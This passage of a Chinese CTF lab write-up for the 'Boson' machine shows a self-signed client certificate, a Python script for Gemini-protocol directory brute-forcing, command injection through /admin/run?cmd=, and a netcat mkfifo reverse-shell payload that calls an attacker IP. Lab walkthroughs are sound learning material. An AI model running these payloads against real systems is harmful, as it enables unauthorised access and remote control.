+</span></span><span class="line"><span class="cl">Organizational Unit Name <span class="o">(</span>eg, section<span class="o">)</span> <span class="o">[]</span>:tyut
+</span></span><span class="line"><span class="cl">Common Name <span class="o">(</span>e.g. server FQDN or YOUR name<span class="o">)</span> <span class="o">[]</span>:boson-admin
+</span></span><span class="line"><span class="cl">Email Address <span class="o">[]</span>:1@qq.com
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Please enter the following <span class="s1">&#39;extra&#39;</span> attributes
+</span></span><span class="line"><span class="cl">to be sent with your certificate request
+</span></span><span class="line"><span class="cl">A challenge password <span class="o">[]</span>:
+</span></span><span class="line"><span class="cl">An optional company name <span class="o">[]</span>:
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 自签证书 有效期十年</span>
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# openssl x509 -req -in boson-admin.csr -signkey boson-admin.key -out boson-admin.crt -days <span class="m">3650</span>
+</span></span><span class="line"><span class="cl">Certificate request self-signature ok
+</span></span><span class="line"><span class="cl"><span class="nv">subject</span><span class="o">=</span><span class="nv">C</span><span class="o">=</span>CN, <span class="nv">ST</span><span class="o">=</span>shanxi, <span class="nv">L</span><span class="o">=</span>taiyuan, <span class="nv">O</span><span class="o">=</span>tyut, <span class="nv">OU</span><span class="o">=</span>tyut, <span class="nv">CN</span><span class="o">=</span>boson-admin, <span class="nv">emailAddress</span><span class="o">=</span>1@qq.com
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>写脚本对 <code>1965</code> 的 <code>Gemini</code> 协议进行目录扫描。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span><span class="lnt">49
+</span><span class="lnt">50
+</span><span class="lnt">51
+</span><span class="lnt">52
+</span><span class="lnt">53
+</span><span class="lnt">54
+</span><span class="lnt">55
+</span><span class="lnt">56
+</span><span class="lnt">57
+</span><span class="lnt">58
+</span><span class="lnt">59
+</span><span class="lnt">60
+</span><span class="lnt">61
+</span><span class="lnt">62
+</span><span class="lnt">63
+</span><span class="lnt">64
+</span><span class="lnt">65
+</span><span class="lnt">66
+</span><span class="lnt">67
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="kn">import</span> <span class="nn">ssl</span>
+</span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="nn">socket</span>
+</span></span><span class="line"><span class="cl"><span class="kn">import</span> <span class="nn">sys</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">gemini_request</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="p">,</span> <span class="n">path</span><span class="p">,</span> <span class="n">certfile</span><span class="o">=</span><span class="kc">None</span><span class="p">,</span> <span class="n">keyfile</span><span class="o">=</span><span class="kc">None</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">3</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="c1"># 构造gemini请求行</span>
+</span></span><span class="line"><span class="cl">    <span class="n">url</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&#34;gemini://</span><span class="si">{</span><span class="n">host</span><span class="si">}</span><span class="s2">:</span><span class="si">{</span><span class="n">port</span><span class="si">}{</span><span class="n">path</span><span class="si">}</span><span class="se">\r\n</span><span class="s2">&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="k">try</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">context</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">create_default_context</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">        <span class="c1"># 关闭证书校验（靶场自签证书）</span>
+</span></span><span class="line"><span class="cl">        <span class="n">context</span><span class="o">.</span><span class="n">check_hostname</span> <span class="o">=</span> <span class="kc">False</span>
+</span></span><span class="line"><span class="cl">        <span class="n">context</span><span class="o">.</span><span class="n">verify_mode</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">CERT_NONE</span>
+</span></span><span class="line"><span class="cl">        <span class="c1"># 加载客户端证书</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">certfile</span> <span class="ow">and</span> <span class="n">keyfile</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">context</span><span class="o">.</span><span class="n">load_cert_chain</span><span class="p">(</span><span class="n">certfile</span><span class="o">=</span><span class="n">certfile</span><span class="p">,</span> <span class="n">keyfile</span><span class="o">=</span><span class="n">keyfile</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="k">with</span> <span class="n">socket</span><span class="o">.</span><span class="n">socket</span><span class="p">(</span><span class="n">socket</span><span class="o">.</span><span class="n">AF_INET</span><span class="p">,</span> <span class="n">socket</span><span class="o">.</span><span class="n">SOCK_STREAM</span><span class="p">)</span> <span class="k">as</span> <span class="n">sock</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">sock</span><span class="o">.</span><span class="n">settimeout</span><span class="p">(</span><span class="n">timeout</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">with</span> <span class="n">context</span><span class="o">.</span><span class="n">wrap_socket</span><span class="p">(</span><span class="n">sock</span><span class="p">)</span> <span class="k">as</span> <span class="n">secure_sock</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">                <span class="n">secure_sock</span><span class="o">.</span><span class="n">connect</span><span class="p">((</span><span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">                <span class="n">secure_sock</span><span class="o">.</span><span class="n">sendall</span><span class="p">(</span><span class="n">url</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+</span></span><span class="line"><span class="cl">                <span class="n">resp</span> <span class="o">=</span> <span class="n">secure_sock</span><span class="o">.</span><span class="n">recv</span><span class="p">(</span><span class="mi">1024</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s2">&#34;utf-8&#34;</span><span class="p">,</span> <span class="n">errors</span><span class="o">=</span><span class="s2">&#34;ignore&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">                <span class="k">return</span> <span class="n">resp</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">except</span> <span class="ne">Exception</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="sa">f</span><span class="s2">&#34;ERROR:</span><span class="si">{</span><span class="nb">str</span><span class="p">(</span><span class="n">e</span><span class="p">)</span><span class="si">}</span><span class="s2">&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">main</span><span class="p">():</span>
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&lt;</span> <span class="mi">4</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="nb">print</span><span class="p">(</span><span class="s2">&#34;Usage: python gemini_brute.py &lt;IP&gt; &lt;PORT&gt; &lt;wordlist&gt; [cert.pem] [key.pem]&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="nb">print</span><span class="p">(</span><span class="s2">&#34;Example:&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="nb">print</span><span class="p">(</span><span class="s2">&#34;  python gemini_brute.py 10.40.102.155 1965 /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-small.txt boson-admin.crt boson-admin.key&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="nb">print</span><span class="p">(</span><span class="s2">&#34;  python gemini_brute.py 10.40.102.155 1965 wordlist.txt&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="k">return</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="n">host</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">    <span class="n">port</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">2</span><span class="p">])</span>
+</span></span><span class="line"><span class="cl">    <span class="n">wordlist_path</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">    <span class="n">cert</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">4</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span><span class="o">&gt;=</span><span class="mi">5</span> <span class="k">else</span> <span class="kc">None</span>
+</span></span><span class="line"><span class="cl">    <span class="n">key</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">5</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span><span class="o">&gt;=</span><span class="mi">6</span> <span class="k">else</span> <span class="kc">None</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">wordlist_path</span><span class="p">,</span> <span class="s2">&#34;r&#34;</span><span class="p">,</span> <span class="n">encoding</span><span class="o">=</span><span class="s2">&#34;utf-8&#34;</span><span class="p">,</span> <span class="n">errors</span><span class="o">=</span><span class="s2">&#34;ignore&#34;</span><span class="p">)</span> <span class="k">as</span> <span class="n">f</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">words</span> <span class="o">=</span> <span class="p">[</span><span class="n">line</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span> <span class="k">for</span> <span class="n">line</span> <span class="ow">in</span> <span class="n">f</span> <span class="k">if</span> <span class="n">line</span><span class="o">.</span><span class="n">strip</span><span class="p">()]</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&#34;[+] Start brute </span><span class="si">{</span><span class="n">host</span><span class="si">}</span><span class="s2">:</span><span class="si">{</span><span class="n">port</span><span class="si">}</span><span class="s2">, total </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">words</span><span class="p">)</span><span class="si">}</span><span class="s2"> paths&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="n">cert</span> <span class="ow">and</span> <span class="n">key</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&#34;[+] Using client cert: </span><span class="si">{</span><span class="n">cert</span><span class="si">}</span><span class="s2"> | </span><span class="si">{</span><span class="n">key</span><span class="si">}</span><span class="s2">&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="nb">print</span><span class="p">(</span><span class="s2">&#34;-&#34;</span><span class="o">*</span><span class="mi">50</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="n">w</span> <span class="ow">in</span> <span class="n">words</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">path</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&#34;/</span><span class="si">{</span><span class="n">w</span><span class="si">}</span><span class="s2">&#34;</span>
+</span></span><span class="line"><span class="cl">        <span class="n">res</span> <span class="o">=</span> <span class="n">gemini_request</span><span class="p">(</span><span class="n">host</span><span class="p">,</span> <span class="n">port</span><span class="p">,</span> <span class="n">path</span><span class="p">,</span> <span class="n">cert</span><span class="p">,</span> <span class="n">key</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="c1"># 拿到第一行状态行</span>
+</span></span><span class="line"><span class="cl">        <span class="n">first_line</span> <span class="o">=</span> <span class="n">res</span><span class="o">.</span><span class="n">splitlines</span><span class="p">()[</span><span class="mi">0</span><span class="p">]</span> <span class="k">if</span> <span class="n">res</span> <span class="k">else</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">first_line</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">&#34;20 &#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&#34;[+] FOUND </span><span class="si">{</span><span class="n">path</span><span class="si">}</span><span class="s2"> | </span><span class="si">{</span><span class="n">first_line</span><span class="si">}</span><span class="s2">&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="k">elif</span> <span class="n">first_line</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">&#34;51 &#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">            <span class="c1"># 51 not found，静默不输出，减少刷屏</span>
+</span></span><span class="line"><span class="cl">            <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">        <span class="k">elif</span> <span class="n">first_line</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">&#34;60 &#34;</span><span class="p">)</span> <span class="ow">or</span> <span class="n">first_line</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">&#34;61 &#34;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&#34;[!] CERT </span><span class="si">{</span><span class="n">path</span><span class="si">}</span><span class="s2"> | </span><span class="si">{</span><span class="n">first_line</span><span class="si">}</span><span class="s2">&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&#34;[-] </span><span class="si">{</span><span class="n">path</span><span class="si">}</span><span class="s2"> | </span><span class="si">{</span><span class="n">first_line</span><span class="si">}</span><span class="s2">&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&#34;__main__&#34;</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">    <span class="n">main</span><span class="p">()</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# python3 gem.py 10.40.102.155 <span class="m">1965</span> /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt 
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Start brute 10.40.102.155:1965, total <span class="m">87662</span> paths
+</span></span><span class="line"><span class="cl">--------------------------------------------------
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# directory-list-2.3-small.txt <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# Copyright <span class="m">2007</span> James Fisher <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# This work is licensed under the Creative Commons <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# Attribution-Share Alike 3.0 License. To view a copy of this <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# license, visit http://creativecommons.org/licenses/by-sa/3.0/ <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# or send a letter to Creative Commons, <span class="m">171</span> Second Street, <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# Suite 300, San Francisco, California, 94105, USA. <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# Priority ordered <span class="k">case</span> sensative list, where entries were found <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# on atleast <span class="m">3</span> different hosts <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /# <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>!<span class="o">]</span> CERT /admin <span class="p">|</span> <span class="m">60</span> client certificate required
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> FOUND /notes <span class="p">|</span> <span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="o">[</span>!<span class="o">]</span> CERT /administration <span class="p">|</span> <span class="m">60</span> client certificate required
+</span></span><span class="line"><span class="cl"><span class="o">[</span>!<span class="o">]</span> CERT /administrator <span class="p">|</span> <span class="m">60</span> client certificate required
+</span></span><span class="line"><span class="cl"><span class="o">[</span>!<span class="o">]</span> CERT /administr8 <span class="p">|</span> <span class="m">60</span> client certificate required
+</span></span><span class="line"><span class="cl"><span class="o">[</span>!<span class="o">]</span> CERT /administrative <span class="p">|</span> <span class="m">60</span> client certificate required
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>使用自签证书访问 <code>/admin</code> 。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# openssl s_client -connect 10.40.102.155:1965 -quiet -cert boson-admin.crt -key boson-admin.key
+</span></span><span class="line"><span class="cl">Connecting to 10.40.102.155
+</span></span><span class="line"><span class="cl">Can<span class="err">&#39;</span>t use SSL_get_servername
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify error:num<span class="o">=</span>18:self-signed certificate
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl">gemini://10.40.102.155:1965/admin
+</span></span><span class="line"><span class="cl"><span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="c1"># CAPSULE OPS</span>
+</span></span><span class="line"><span class="cl">Authenticated as <span class="nv">CN</span><span class="o">=</span>boson-admin.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="o">=</span>&gt; /admin/run?cmd<span class="o">=</span>id Run diagnostic: <span class="nv">id</span>
+</span></span><span class="line"><span class="cl"><span class="o">=</span>&gt; /admin/run?cmd<span class="o">=</span>cat%20/home/boson/user.txt Read user flag
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Diagnostics run as the capsule service account.
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>通过 <code>/admin/run</code> 的 <code>cmd</code> 参数可以进行命令执行。</p>
+<p>读取 user flag：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# openssl s_client -connect 10.40.102.155:1965 -quiet -cert boson-admin.crt -key boson-admin.key
+</span></span><span class="line"><span class="cl">Connecting to 10.40.102.155
+</span></span><span class="line"><span class="cl">Can<span class="err">&#39;</span>t use SSL_get_servername
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify error:num<span class="o">=</span>18:self-signed certificate
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl">gemini://10.40.102.155:1965/admin/run?cmd<span class="o">=</span>cat%20/home/boson/user.txt
+</span></span><span class="line"><span class="cl"><span class="m">20</span> text/plain
+</span></span><span class="line"><span class="cl">flag<span class="o">{</span>user-a208bd27ad09fecb1f65f38bb38c186c<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>反弹 Shell：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# hURL -U <span class="s1">&#39;rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2&gt;&amp;1|nc 10.40.102.70 1234 &gt;/tmp/f&#39;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Original    :: rm -f /tmp/f<span class="p">;</span>mkfifo /tmp/f<span class="p">;</span>cat /tmp/f<span class="p">|</span>sh -i 2&gt;<span class="p">&amp;</span>1<span class="p">|</span>nc 10.40.102.70 <span class="m">1234</span> &gt;/tmp/f
+</span></span><span class="line"><span class="cl">URL ENcoded :: rm%20-f%20%2Ftmp%2Ff%3Bmkfifo%20%2Ftmp%2Ff%3Bcat%20%2Ftmp%2Ff%7Csh%20-i%202%3E%261%7Cnc%2010.40.102.70%201234%20%3E%2Ftmp%2Ff
+</span></span><span class="line"><span class="cl">                                                                                        
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# openssl s_client -connect 10.40.102.155:1965 -quiet -cert boson-admin.crt -key boson-admin.key
+</span></span><span class="line"><span class="cl">Connecting to 10.40.102.155
+</span></span><span class="line"><span class="cl">Can<span class="err">&#39;</span>t use SSL_get_servername
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify error:num<span class="o">=</span>18:self-signed certificate
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl">gemini://10.40.102.155:1965/admin/run?cmd<span class="o">=</span>rm%20-f%20%2Ftmp%2Ff%3Bmkfifo%20%2Ftmp%2Ff%3Bcat%20%2Ftmp%2Ff%7Csh%20-i%202%3E%261%7Cnc%2010.40.102.70%201234%20%3E%2Ftmp%2Ff
+</span></span></code></pre></td></tr></table>
+</div>
+</div><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nc -lvnp <span class="m">1234</span>                               
+</span></span><span class="line"><span class="cl">listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">1234</span> ...
+</span></span><span class="line"><span class="cl">connect to <span class="o">[</span>10.40.102.70<span class="o">]</span> from <span class="o">(</span>UNKNOWN<span class="o">)</span> <span class="o">[</span>10.40.102.155<span class="o">]</span> <span class="m">34889</span>
+</span></span><span class="line"><span class="cl">sh: can<span class="err">&#39;</span>t access tty<span class="p">;</span> job control turned off
+</span></span><span class="line"><span class="cl">/ $ id
